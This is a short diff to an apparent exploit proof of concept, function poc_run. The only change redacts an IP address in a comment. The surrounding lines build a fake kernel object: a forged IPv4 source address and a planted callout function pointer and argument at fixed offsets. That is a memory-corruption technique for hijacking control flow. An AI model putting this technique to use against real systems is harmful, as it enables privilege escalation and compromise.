@@ -46,7 +46,7 @@ function poc_run() {
   write8(fake, 0x10); // valid source sockaddr: len
   write8(fake + 1, 2); // AF_INET
   write16(fake + 2, 0);
-  write32(fake + 4, 0x0100007f); // 127.0.0.1
+  write32(fake + 4, 0x0100007f); // <redacted-ip>
   write64(fake + 0x30, P104_CANARY); // callout fn
   write64(fake + 0x38, P104_ARG); // callout arg
   write64(fake + 0x48, 0); // task ta_link
